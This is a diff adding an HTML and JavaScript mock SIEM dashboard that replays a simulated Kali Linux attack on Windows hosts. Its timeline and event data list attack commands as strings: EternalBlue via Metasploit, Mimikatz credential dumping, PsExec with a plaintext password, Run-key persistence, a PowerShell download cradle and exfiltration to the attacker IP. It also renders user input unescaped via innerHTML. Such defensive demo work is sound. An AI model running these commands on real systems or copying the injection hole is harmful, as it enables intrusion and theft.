@@ -1,0 +1,1102 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Kali Linux Attack Dashboard</title>
+    <!-- Tailwind CSS via CDN -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    <!-- Recharts for charts -->
+    <script src="https://unpkg.com/recharts/umd/Recharts.min.js"></script>
+    <style>
+        .fade-in {
+            animation: fadeIn 0.5s;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+        
+        .scrollbar-hide::-webkit-scrollbar {
+            display: none;
+        }
+        
+        .scrollbar-hide {
+            -ms-overflow-style: none;
+            scrollbar-width: none;
+        }
+        
+        .slice-hover {
+            transition: transform 0.2s ease, filter 0.2s ease;
+        }
+        
+        .slice-hover:hover {
+            transform: scale(1.05);
+            filter: brightness(1.2);
+        }
+        
+        .tooltip {
+            position: absolute;
+            background: rgba(0, 0, 0, 0.8);
+            color: white;
+            padding: 8px 12px;
+            border-radius: 4px;
+            font-size: 12px;
+            pointer-events: none;
+            opacity: 0;
+            transition: opacity 0.3s;
+            z-index: 100;
+        }
+        
+        .highlighted {
+            opacity: 1;
+            stroke: white;
+            stroke-width: 2;
+        }
+        
+        .dimmed {
+            opacity: 0.3;
+        }
+    </style>
+</head>
+<body class="min-h-screen bg-gray-50">
+    <div id="app">
+        <!-- Header -->
+        <header class="bg-gradient-to-r from-red-900 to-red-700 text-white shadow-lg">
+            <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+                <div class="flex items-center justify-between h-16">
+                    <div class="flex items-center space-x-3">
+                        <svg class="h-8 w-8" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M20.618 5.984A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.04A12.02 12.02 0 003 9c0 5.591 3.824 10.29 9 11.622 5.176-1.332 9-6.03 9-11.622 0-1.042-.133-2.052-.382-3.016z"></path>
+                        </svg>
+                        <div>
+                            <h1 class="text-xl font-bold">ACTIVE ATTACK DETECTED</h1>
+                            <p class="text-sm text-red-200">Kali Linux → Windows Systems</p>
+                        </div>
+                    </div>
+                    <div class="flex items-center space-x-4">
+                        <div class="flex items-center space-x-2 text-sm">
+                            <div class="w-3 h-3 bg-red-400 rounded-full animate-pulse"></div>
+                            <span>INCIDENT ACTIVE</span>
+                        </div>
+                        <div class="text-sm">Attacker IP: 192.168.1.200</div>
+                    </div>
+                </div>
+            </div>
+        </header>
+
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 py-8">
+            <!-- Attack Overview Stats -->
+            <div class="grid grid-cols-1 md:grid-cols-5 gap-6 mb-8">
+                <div class="bg-white rounded-lg shadow p-6 border-l-4 border-red-500">
+                    <div class="flex items-center justify-between">
+                        <div>
+                            <p class="text-sm font-medium text-gray-600">Attack Duration</p>
+                            <p class="text-2xl font-bold text-red-600">90 min</p>
+                        </div>
+                        <svg class="h-8 w-8 text-red-500" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M22 12h-4l-3 9L9 3l-3 9H2"></path>
+                        </svg>
+                    </div>
+                </div>
+                
+                <div class="bg-white rounded-lg shadow p-6 border-l-4 border-orange-500">
+                    <div class="flex items-center justify-between">
+                        <div>
+                            <p class="text-sm font-medium text-gray-600">Attack Phases</p>
+                            <p class="text-2xl font-bold text-orange-600">10</p>
+                        </div>
+                        <svg class="h-8 w-8 text-orange-500" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M8 9l3 3-3 3m5 0h3"></path>
+                        </svg>
+                    </div>
+                </div>
+                
+                <div class="bg-white rounded-lg shadow p-6 border-l-4 border-yellow-500">
+                    <div class="flex items-center justify-between">
+                        <div>
+                            <p class="text-sm font-medium text-gray-600">Affected Systems</p>
+                            <p class="text-2xl font-bold text-yellow-600">3</p>
+                        </div>
+                        <svg class="h-8 w-8 text-yellow-500" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2z"></path>
+                            <circle cx="12" cy="12" r="3"></circle>
+                        </svg>
+                    </div>
+                </div>
+                
+                <div class="bg-white rounded-lg shadow p-6 border-l-4 border-red-600">
+                    <div class="flex items-center justify-between">
+                        <div>
+                            <p class="text-sm font-medium text-gray-600">Critical Events</p>
+                            <p class="text-2xl font-bold text-red-700">15</p>
+                        </div>
+                        <svg class="h-8 w-8 text-red-600" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-2.5L13.732 4c-.77-.833-1.732-.833-2.5 0L4.268 16.5c-.77.833.192 2.5 1.732 2.5z"></path>
+                        </svg>
+                    </div>
+                </div>
+                
+                <div class="bg-white rounded-lg shadow p-6 border-l-4 border-purple-500">
+                    <div class="flex items-center justify-between">
+                        <div>
+                            <p class="text-sm font-medium text-gray-600">MITRE Techniques</p>
+                            <p class="text-2xl font-bold text-purple-600">12</p>
+                        </div>
+                        <svg class="h-8 w-8 text-purple-500" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M20.618 5.984A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.04A12.02 12.02 0 003 9c0 5.591 3.824 10.29 9 11.622 5.176-1.332 9-6.03 9-11.622 0-1.042-.133-2.052-.382-3.016z"></path>
+                        </svg>
+                    </div>
+                </div>
+            </div>
+
+            <div class="grid grid-cols-1 lg:grid-cols-3 gap-8">
+                <!-- Left Column - Query Interface and Timeline -->
+                <div class="lg:col-span-2 space-y-6">
+                    <!-- NLP Query Interface -->
+                    <div class="bg-white rounded-lg shadow">
+                        <div class="p-6 border-b border-gray-200">
+                            <h2 class="text-lg font-semibold text-gray-900 mb-4">NLP SIEM Query Interface</h2>
+                            
+                            <div class="relative">
+                                <svg class="absolute left-3 top-1/2 transform -translate-y-1/2 h-5 w-5 text-gray-400" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M21 21l-6-6m2-5a7 7 0 11-14 0 7 7 0 0114 0z"></path>
+                                </svg>
+                                <input
+                                    type="text"
+                                    id="query-input"
+                                    class="w-full pl-10 pr-4 py-3 border border-gray-300 rounded-lg focus:ring-2 focus:ring-blue-500 focus:border-transparent"
+                                    placeholder="Ask about the attack: 'Show me the EternalBlue exploitation details'"
+                                />
+                                <button
+                                    id="query-btn"
+                                    class="absolute right-2 top-1/2 transform -translate-y-1/2 bg-blue-600 text-white px-4 py-1.5 rounded-md hover:bg-blue-700"
+                                >
+                                    Query
+                                </button>
+                            </div>
+
+                            <div class="mt-4">
+                                <p class="text-sm text-gray-600 mb-2">Attack-focused queries:</p>
+                                <div class="flex flex-wrap gap-2" id="predefined-queries">
+                                    <button class="text-xs bg-red-50 hover:bg-red-100 text-red-700 px-3 py-1 rounded-full border border-red-200">
+                                        Show me reconnaissance activities
+                                    </button>
+                                    <button class="text-xs bg-red-50 hover:bg-red-100 text-red-700 px-3 py-1 rounded-full border border-red-200">
+                                        What exploitation techniques were used?
+                                    </button>
+                                    <button class="text-xs bg-red-50 hover:bg-red-100 text-red-700 px-3 py-1 rounded-full border border-red-200">
+                                        How did the attacker achieve persistence?
+                                    </button>
+                                    <button class="text-xs bg-red-50 hover:bg-red-100 text-red-700 px-3 py-1 rounded-full border border-red-200">
+                                        Show credential dumping attempts
+                                    </button>
+                                    <button class="text-xs bg-red-50 hover:bg-red-100 text-red-700 px-3 py-1 rounded-full border border-red-200">
+                                        Analyze lateral movement activities
+                                    </button>
+                                </div>
+                            </div>
+                        </div>
+
+                        <!-- Conversation History -->
+                        <div class="p-6 max-h-96 overflow-y-auto scrollbar-hide" id="conversation-history">
+                            <div class="text-center text-gray-500 py-8">
+                                <svg class="h-12 w-12 mx-auto mb-4 text-red-300" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-2.5L13.732 4c-.77-.833-1.732-.833-2.5 0L4.268 16.5c-.77.833.192 2.5 1.732 2.5z"></path>
+                                </svg>
+                                <p class="text-red-600 font-medium">ACTIVE ATTACK IN PROGRESS</p>
+                                <p class="text-sm mt-2">Query the SIEM to analyze the attack chain</p>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Attack Timeline -->
+                    <div class="bg-white rounded-lg shadow">
+                        <div class="p-6 border-b border-gray-200">
+                            <h3 class="text-lg font-semibold text-gray-900">Attack Chain Timeline</h3>
+                            <p class="text-sm text-gray-600">Kali Linux attack progression against Windows systems</p>
+                        </div>
+                        <div class="p-6">
+                            <div class="space-y-4" id="attack-timeline">
+                                <!-- Timeline items will be populated here -->
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Results Display -->
+                    <div class="bg-white rounded-lg shadow border border-red-200 hidden" id="results-container">
+                        <div class="p-6 border-b border-red-200 bg-red-50">
+                            <h3 class="text-lg font-semibold text-red-900" id="results-title"></h3>
+                            <p class="text-sm text-red-700" id="results-description"></p>
+                        </div>
+                        <div class="p-6">
+                            <div class="overflow-x-auto">
+                                <table class="w-full text-sm">
+                                    <thead>
+                                        <tr class="border-b border-gray-200">
+                                            <th class="text-left py-2 text-gray-600">Timestamp</th>
+                                            <th class="text-left py-2 text-gray-600">Event Details</th>
+                                            <th class="text-left py-2 text-gray-600">Source/Target</th>
+                                            <th class="text-left py-2 text-gray-600">Tool/Method</th>
+                                            <th class="text-left py-2 text-gray-600">Status</th>
+                                        </tr>
+                                    </thead>
+                                    <tbody id="results-table-body">
+                                        <!-- Results will be populated here -->
+                                    </tbody>
+                                </table>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Attack Progression Chart -->
+                    <div class="bg-white rounded-lg shadow">
+                        <div class="p-6 border-b border-gray-200">
+                            <h3 class="text-lg font-semibold text-gray-900">Attack Progression Over Time</h3>
+                            <p class="text-sm text-gray-600">Escalation of attack techniques during the incident</p>
+                        </div>
+                        <div class="p-6">
+                            <div id="attack-progression-chart" style="height: 300px;"></div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- Right Column - Attack Details and Intelligence -->
+                <div class="space-y-6">
+                    <!-- Attack Source Information -->
+                    <div class="bg-white rounded-lg shadow border-l-4 border-red-500">
+                        <div class="p-6">
+                            <h3 class="text-lg font-semibold text-red-900 mb-4">🥷 Attacker Profile</h3>
+                            <div class="space-y-3 text-sm">
+                                <div class="flex justify-between">
+                                    <span class="text-gray-600">Source IP:</span>
+                                    <span class="font-mono text-red-600">192.168.1.200</span>
+                                </div>
+                                <div class="flex justify-between">
+                                    <span class="text-gray-600">OS Detected:</span>
+                                    <span class="text-red-600">Kali Linux 2024.2</span>
+                                </div>
+                                <div class="flex justify-between">
+                                    <span class="text-gray-600">Primary Tools:</span>
+                                    <span class="text-red-600">Metasploit, Nmap</span>
+                                </div>
+                                <div class="flex justify-between">
+                                    <span class="text-gray-600">Attack Vector:</span>
+                                    <span class="text-red-600">Network-based</span>
+                                </div>
+                                <div class="flex justify-between">
+                                    <span class="text-gray-600">Skill Level:</span>
+                                    <span class="text-red-600">Advanced</span>
+                                </div>
+                            </div>
+                            
+                            <div class="mt-4 p-3 bg-red-50 border border-red-200 rounded">
+                                <h4 class="font-medium text-red-800 mb-2">⚠️ Threat Assessment</h4>
+                                <ul class="text-xs text-red-700 space-y-1">
+                                    <li>• Sophisticated multi-stage attack</li>
+                                    <li>• Knowledge of Windows internals</li>
+                                    <li>• Uses legitimate tools for evasion</li>
+                                    <li>• Persistence mechanisms deployed</li>
+                                </ul>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Affected Systems -->
+                    <div class="bg-white rounded-lg shadow">
+                        <div class="p-6">
+                            <h3 class="text-lg font-semibold text-gray-900 mb-4">🎯 Compromised Systems</h3>
+                            <div class="space-y-3" id="compromised-systems">
+                                <!-- Systems will be populated here -->
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- MITRE ATT&CK Mapping -->
+                    <div class="bg-white rounded-lg shadow">
+                        <div class="p-6">
+                            <h3 class="text-lg font-semibold text-gray-900 mb-4">🎯 MITRE ATT&CK Techniques</h3>
+                            <div class="space-y-2 text-sm" id="mitre-techniques">
+                                <!-- Techniques will be populated here -->
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Recommended Actions -->
+                    <div class="bg-white rounded-lg shadow border-l-4 border-blue-500">
+                        <div class="p-6">
+                            <h3 class="text-lg font-semibold text-blue-900 mb-4">🛡️ Immediate Actions</h3>
+                            <div class="space-y-3 text-sm" id="recommended-actions">
+                                <!-- Actions will be populated here -->
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Attack Timeline Data - Simulating a real Kali Linux attack
+        const attackTimeline = [
+            {
+                phase: "Reconnaissance",
+                time: "2024-09-20 08:15:30",
+                tool: "Nmap",
+                command: "nmap -sS -O 192.168.1.100",
+                description: "Port scanning and OS fingerprinting from Kali Linux",
+                severity: "low",
+                detectedBy: ["Network Monitor", "Intrusion Detection"],
+                mitre: "T1046"
+            },
+            {
+                phase: "Enumeration",
+                time: "2024-09-20 08:22:15",
+                tool: "Enum4linux",
+                command: "enum4linux -a 192.168.1.100",
+                description: "SMB enumeration to discover shares and users",
+                severity: "medium",
+                detectedBy: ["SMB Monitor", "Log Analytics"],
+                mitre: "T1135"
+            },
+            {
+                phase: "Vulnerability Scanning",
+                time: "2024-09-20 08:28:45",
+                tool: "OpenVAS/Nessus",
+                command: "openvas-cli -T csv --target=192.168.1.100",
+                description: "Automated vulnerability assessment",
+                severity: "medium",
+                detectedBy: ["Vulnerability Monitor"],
+                mitre: "T1595"
+            },
+            {
+                phase: "Initial Access",
+                time: "2024-09-20 08:45:22",
+                tool: "Metasploit",
+                command: "use exploit/windows/smb/ms17_010_eternalblue",
+                description: "EternalBlue exploit attempt against Windows SMB",
+                severity: "critical",
+                detectedBy: ["EDR", "Network IPS", "Behavioral Analysis"],
+                mitre: "T1210"
+            },
+            {
+                phase: "Code Execution",
+                time: "2024-09-20 08:47:10",
+                tool: "Meterpreter",
+                command: "meterpreter > shell",
+                description: "Remote code execution achieved, shell spawned",
+                severity: "critical",
+                detectedBy: ["Process Monitor", "Memory Scanner"],
+                mitre: "T1059"
+            },
+            {
+                phase: "Privilege Escalation",
+                time: "2024-09-20 08:52:33",
+                tool: "PowerSploit",
+                command: "Invoke-PrivescAudit",
+                description: "Local privilege escalation using PowerSploit",
+                severity: "critical",
+                detectedBy: ["PowerShell Logging", "Token Monitor"],
+                mitre: "T1068"
+            },
+            {
+                phase: "Persistence",
+                time: "2024-09-20 09:05:18",
+                tool: "Registry",
+                command: "reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+                description: "Registry key modification for persistence",
+                severity: "high",
+                detectedBy: ["Registry Monitor", "Startup Monitor"],
+                mitre: "T1547.001"
+            },
+            {
+                phase: "Credential Dumping",
+                time: "2024-09-20 09:15:42",
+                tool: "Mimikatz",
+                command: "sekurlsa::logonpasswords",
+                description: "Credential harvesting from memory",
+                severity: "critical",
+                detectedBy: ["Memory Protection", "Credential Guard"],
+                mitre: "T1003.001"
+            },
+            {
+                phase: "Lateral Movement",
+                time: "2024-09-20 09:28:55",
+                tool: "PsExec",
+                command: "psexec \\\\192.168.1.101 -u admin -p password123",
+                description: "Moving to additional systems using stolen credentials",
+                severity: "high",
+                detectedBy: ["Process Monitor", "Network Monitor"],
+                mitre: "T1570"
+            },
+            {
+                phase: "Data Exfiltration",
+                time: "2024-09-20 09:45:20",
+                tool: "PowerShell",
+                command: "Invoke-WebRequest -Uri http://192.168.1.200/upload",
+                description: "Sensitive data exfiltration to attacker server",
+                severity: "critical",
+                detectedBy: ["DLP", "Network Monitor", "DNS Monitor"],
+                mitre: "T1041"
+            }
+        ];
+
+        // Mock SIEM Events for the attack
+        const mockSiemEvents = {
+            reconnaissance: [
+                { timestamp: '2024-09-20 08:15:30', source_ip: '192.168.1.200', dest_ip: '192.168.1.100', event: 'Port Scan Detected', ports: '22,80,135,139,445', tool: 'Nmap' },
+                { timestamp: '2024-09-20 08:16:15', source_ip: '192.168.1.200', dest_ip: '192.168.1.100', event: 'OS Fingerprinting', detected_os: 'Windows 10', tool: 'Nmap' },
+                { timestamp: '2024-09-20 08:18:22', source_ip: '192.168.1.200', dest_ip: '192.168.1.100', event: 'Service Enumeration', services: 'SMB, RDP, HTTP', tool: 'Nmap' }
+            ],
+            exploitation: [
+                { timestamp: '2024-09-20 08:45:22', source_ip: '192.168.1.200', dest_ip: '192.168.1.100', event: 'EternalBlue Exploit', vulnerability: 'MS17-010', status: 'SUCCESS' },
+                { timestamp: '2024-09-20 08:47:10', process: 'cmd.exe', parent: 'svchost.exe', event: 'Suspicious Process Spawn', severity: 'HIGH' },
+                { timestamp: '2024-09-20 08:47:25', process: 'powershell.exe', command: 'IEX (New-Object Net.WebClient).DownloadString', event: 'Malicious PowerShell' }
+            ],
+            persistence: [
+                { timestamp: '2024-09-20 09:05:18', registry_key: 'HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run', value: 'WindowsUpdate', event: 'Registry Persistence' },
+                { timestamp: '2024-09-20 09:06:33', file_path: 'C:\\Windows\\System32\\evil.exe', event: 'Malicious File Dropped', hash: 'a1b2c3d4e5f6...' },
+                { timestamp: '2024-09-20 09:07:45', service: 'WindowsUpdateService', event: 'Malicious Service Created', startup: 'Automatic' }
+            ],
+            credential_access: [
+                { timestamp: '2024-09-20 09:15:42', process: 'lsass.exe', event: 'Memory Access Attempt', tool: 'Mimikatz', status: 'DETECTED' },
+                { timestamp: '2024-09-20 09:16:15', event: 'Credential Dumping Detected', method: 'LSASS Memory', affected_users: 'admin, jdoe, service_account' },
+                { timestamp: '2024-09-20 09:17:30', event: 'Password Hash Extracted', users: '3 accounts', algorithm: 'NTLM' }
+            ],
+            lateral_movement: [
+                { timestamp: '2024-09-20 09:28:55', source: '192.168.1.100', dest: '192.168.1.101', method: 'PsExec', user: 'admin', event: 'Lateral Movement' },
+                { timestamp: '2024-09-20 09:30:20', source: '192.168.1.100', dest: '192.168.1.102', method: 'WMI', user: 'admin', event: 'Remote Execution' },
+                { timestamp: '2024-09-20 09:32:15', event: 'Pass-the-Hash Attack', source: '192.168.1.100', method: 'NTLM Relay' }
+            ]
+        };
+
+        // Attack progression chart data
+        const attackProgressData = [
+            { time: '08:15', reconnaissance: 1, exploitation: 0, persistence: 0, exfiltration: 0 },
+            { time: '08:30', reconnaissance: 3, exploitation: 0, persistence: 0, exfiltration: 0 },
+            { time: '08:45', reconnaissance: 3, exploitation: 1, persistence: 0, exfiltration: 0 },
+            { time: '09:00', reconnaissance: 3, exploitation: 2, persistence: 1, exfiltration: 0 },
+            { time: '09:15', reconnaissance: 3, exploitation: 3, persistence: 2, exfiltration: 0 },
+            { time: '09:30', reconnaissance: 3, exploitation: 3, persistence: 3, exfiltration: 1 },
+            { time: '09:45', reconnaissance: 3, exploitation: 3, persistence: 3, exfiltration: 2 }
+        ];
+
+        // State variables
+        let conversationHistory = [];
+        let isProcessing = false;
+        let selectedPhase = null;
+
+        // DOM Elements
+        const queryInput = document.getElementById('query-input');
+        const queryBtn = document.getElementById('query-btn');
+        const conversationHistoryEl = document.getElementById('conversation-history');
+        const resultsContainer = document.getElementById('results-container');
+        const resultsTitle = document.getElementById('results-title');
+        const resultsDescription = document.getElementById('results-description');
+        const resultsTableBody = document.getElementById('results-table-body');
+        const attackTimelineEl = document.getElementById('attack-timeline');
+        const compromisedSystemsEl = document.getElementById('compromised-systems');
+        const mitreTechniquesEl = document.getElementById('mitre-techniques');
+        const recommendedActionsEl = document.getElementById('recommended-actions');
+        const predefinedQueriesEl = document.getElementById('predefined-queries');
+
+        // Initialize
+        document.addEventListener('DOMContentLoaded', function() {
+            // Add event listeners
+            queryBtn.addEventListener('click', handleQuery);
+            queryInput.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter') {
+                    handleQuery();
+                }
+            });
+            
+            // Add predefined query handlers
+            const predefinedButtons = predefinedQueriesEl.querySelectorAll('button');
+            predefinedButtons.forEach(button => {
+                button.addEventListener('click', function() {
+                    queryInput.value = this.textContent;
+                });
+            });
+            
+            // Render initial content
+            renderAttackTimeline();
+            renderCompromisedSystems();
+            renderMitreTechniques();
+            renderRecommendedActions();
+            renderAttackProgressionChart();
+        });
+
+        // Natural Language Processing simulation
+        function processNLQuery(userQuery) {
+            const lowerQuery = userQuery.toLowerCase();
+            
+            if (lowerQuery.includes('reconnaissance') || lowerQuery.includes('scan') || lowerQuery.includes('nmap')) {
+                return {
+                    type: 'reconnaissance',
+                    title: 'Reconnaissance Phase Detection',
+                    description: 'Network scanning and enumeration activities from Kali Linux',
+                    data: mockSiemEvents.reconnaissance,
+                    elasticQuery: '{"bool":{"must":[{"match":{"event.category":"network"}},{"match":{"source.ip":"192.168.1.200"}},{"range":{"@timestamp":{"gte":"2024-09-20T08:15:00"}}}]}}',
+                    mitreAttack: 'T1046 - Network Service Scanning',
+                    insights: [
+                        'Systematic port scanning detected from 192.168.1.200',
+                        'OS fingerprinting indicates attacker knowledge gathering',
+                        'Multiple services enumerated: SMB, RDP, HTTP'
+                    ]
+                };
+            }
+            
+            if (lowerQuery.includes('exploit') || lowerQuery.includes('eternalblue') || lowerQuery.includes('ms17-010')) {
+                return {
+                    type: 'exploitation',
+                    title: 'Exploitation Phase - EternalBlue Attack',
+                    description: 'SMB vulnerability exploitation using Metasploit from Kali Linux',
+                    data: mockSiemEvents.exploitation,
+                    elasticQuery: '{"bool":{"must":[{"match":{"event.action":"exploit_attempt"}},{"match":{"vulnerability.id":"MS17-010"}},{"match":{"process.name":"svchost.exe"}}]}}',
+                    mitreAttack: 'T1210 - Exploitation of Remote Services',
+                    insights: [
+                        'EternalBlue exploit successfully executed',
+                        'Suspicious process spawning from svchost.exe',
+                        'PowerShell download cradle detected'
+                    ]
+                };
+            }
+            
+            if (lowerQuery.includes('persistence') || lowerQuery.includes('registry') || lowerQuery.includes('startup')) {
+                return {
+                    type: 'persistence',
+                    title: 'Persistence Mechanisms',
+                    description: 'Registry modifications and service creation for persistence',
+                    data: mockSiemEvents.persistence,
+                    elasticQuery: '{"bool":{"must":[{"match":{"winlog.event_data.EventType":"SetValue"}},{"wildcard":{"winlog.event_data.TargetObject":"*CurrentVersion\\\\Run*"}}]}}',
+                    mitreAttack: 'T1547.001 - Registry Run Keys',
+                    insights: [
+                        'Registry run key modified for persistence',
+                        'Malicious executable dropped in System32',
+                        'Windows service created with automatic startup'
+                    ]
+                };
+            }
+            
+            if (lowerQuery.includes('credential') || lowerQuery.includes('mimikatz') || lowerQuery.includes('password')) {
+                return {
+                    type: 'credential_access',
+                    title: 'Credential Access - Mimikatz Activity',
+                    description: 'Memory dumping and credential harvesting detected',
+                    data: mockSiemEvents.credential_access,
+                    elasticQuery: '{"bool":{"must":[{"match":{"process.name":"lsass.exe"}},{"match":{"event.action":"memory_access"}},{"exists":{"field":"process.parent.name"}}]}}',
+                    mitreAttack: 'T1003.001 - LSASS Memory',
+                    insights: [
+                        'LSASS memory access attempt blocked',
+                        'Credential dumping tools detected',
+                        '3 user accounts potentially compromised'
+                    ]
+                };
+            }
+            
+            if (lowerQuery.includes('lateral') || lowerQuery.includes('movement') || lowerQuery.includes('psexec')) {
+                return {
+                    type: 'lateral_movement',
+                    title: 'Lateral Movement Activities',
+                    description: 'Spread to additional systems using stolen credentials',
+                    data: mockSiemEvents.lateral_movement,
+                    elasticQuery: '{"bool":{"must":[{"match":{"event.action":"remote_execution"}},{"terms":{"process.name":["psexec.exe","wmic.exe"]}},{"exists":{"field":"destination.ip"}}]}}',
+                    mitreAttack: 'T1570 - Lateral Tool Transfer',
+                    insights: [
+                        'PsExec remote execution to 192.168.1.101',
+                        'WMI lateral movement attempt detected',
+                        'Pass-the-hash attack in progress'
+                    ]
+                };
+            }
+            
+            // Attack timeline overview
+            return {
+                type: 'timeline',
+                title: 'Complete Attack Chain Analysis',
+                description: 'Full Kali Linux attack progression against Windows targets',
+                data: attackTimeline.slice(0, 5),
+                elasticQuery: '{"bool":{"must":[{"range":{"@timestamp":{"gte":"2024-09-20T08:15:00","lte":"2024-09-20T09:45:00"}}},{"match":{"tags":"attack_chain"}}]}}',
+                mitreAttack: 'Multiple MITRE ATT&CK Techniques',
+                insights: [
+                    '10-phase attack executed over 90 minutes',
+                    'Complete kill chain from recon to exfiltration',
+                    'Multiple MITRE ATT&CK techniques identified'
+                ]
+            };
+        }
+
+        async function handleQuery() {
+            if (!queryInput.value.trim() || isProcessing) return;
+            
+            isProcessing = true;
+            queryBtn.textContent = 'Analyzing...';
+            queryBtn.disabled = true;
+            
+            // Add user query to conversation
+            const userMessage = { type: 'user', content: queryInput.value, timestamp: new Date() };
+            conversationHistory.push(userMessage);
+            renderConversation();
+            
+            // Simulate API processing delay
+            await new Promise(resolve => setTimeout(resolve, 1500));
+            
+            const result = processNLQuery(queryInput.value);
+            
+            // Add bot response to conversation
+            const botMessage = { 
+                type: 'bot', 
+                content: result, 
+                timestamp: new Date(),
+                rawQuery: queryInput.value 
+            };
+            conversationHistory.push(botMessage);
+            
+            renderConversation();
+            showResults(result);
+            
+            queryInput.value = '';
+            isProcessing = false;
+            queryBtn.textContent = 'Query';
+            queryBtn.disabled = false;
+        }
+
+        function renderConversation() {
+            conversationHistoryEl.innerHTML = '';
+            
+            if (conversationHistory.length === 0) {
+                conversationHistoryEl.innerHTML = `
+                    <div class="text-center text-gray-500 py-8">
+                        <svg class="h-12 w-12 mx-auto mb-4 text-red-300" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-2.5L13.732 4c-.77-.833-1.732-.833-2.5 0L4.268 16.5c-.77.833.192 2.5 1.732 2.5z"></path>
+                        </svg>
+                        <p class="text-red-600 font-medium">ACTIVE ATTACK IN PROGRESS</p>
+                        <p class="text-sm mt-2">Query the SIEM to analyze the attack chain</p>
+                    </div>
+                `;
+                return;
+            }
+            
+            conversationHistory.forEach(message => {
+                if (message.type === 'user') {
+                    const messageEl = document.createElement('div');
+                    messageEl.className = 'flex justify-end mb-4 fade-in';
+                    messageEl.innerHTML = `
+                        <div class="bg-blue-600 text-white rounded-lg px-4 py-2 max-w-xs lg:max-w-md">
+                            <p class="text-sm">${message.content}</p>
+                        </div>
+                    `;
+                    conversationHistoryEl.appendChild(messageEl);
+                } else {
+                    const messageEl = document.createElement('div');
+                    messageEl.className = 'flex justify-start mb-4 fade-in';
+                    messageEl.innerHTML = `
+                        <div class="bg-red-50 border border-red-200 rounded-lg px-4 py-3 max-w-full">
+                            <div class="flex items-center space-x-2 mb-2">
+                                <svg class="h-4 w-4 text-red-600" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-2.5L13.732 4c-.77-.833-1.732-.833-2.5 0L4.268 16.5c-.77.833.192 2.5 1.732 2.5z"></path>
+                                </svg>
+                                <span class="text-sm font-medium text-red-900">${message.content.title}</span>
+                            </div>
+                            <p class="text-sm text-gray-700 mb-2">${message.content.description}</p>
+                            
+                            <div class="bg-gray-900 text-green-400 text-xs p-2 rounded mt-2 font-mono">
+                                <div class="text-gray-400 mb-1">Elasticsearch Query:</div>
+                                <div class="overflow-x-auto">${message.content.elasticQuery}</div>
+                            </div>
+                            
+                            <div class="mt-2 p-2 bg-yellow-50 border border-yellow-200 rounded">
+                                <p class="text-xs font-medium text-yellow-800">MITRE ATT&CK: ${message.content.mitreAttack}</p>
+                            </div>
+                            
+                            <div class="mt-3">
+                                <p class="text-xs font-medium text-gray-700 mb-1">Threat Intelligence:</p>
+                                <ul class="text-xs text-gray-600 space-y-1">
+                                    ${message.content.insights.map(insight => `
+                                        <li class="flex items-start space-x-1">
+                                            <span class="text-red-500 mt-0.5">⚠</span>
+                                            <span>${insight}</span>
+                                        </li>
+                                    `).join('')}
+                                </ul>
+                            </div>
+                        </div>
+                    `;
+                    conversationHistoryEl.appendChild(messageEl);
+                }
+            });
+            
+            conversationHistoryEl.scrollTop = conversationHistoryEl.scrollHeight;
+        }
+
+        function showResults(result) {
+            resultsTitle.textContent = result.title;
+            resultsDescription.textContent = result.description;
+            
+            // Clear previous results
+            resultsTableBody.innerHTML = '';
+            
+            // Add new results
+            result.data.forEach(item => {
+                const row = document.createElement('tr');
+                row.className = 'border-b border-gray-100 hover:bg-red-25 fade-in';
+                
+                let detailsHtml = '';
+                if (item.event) {
+                    detailsHtml = `<div class="text-gray-900 font-medium">${item.event}</div>`;
+                    if (item.vulnerability) detailsHtml += `<div class="text-xs text-red-600">CVE: ${item.vulnerability}</div>`;
+                    if (item.ports) detailsHtml += `<div class="text-xs text-gray-500">Ports: ${item.ports}</div>`;
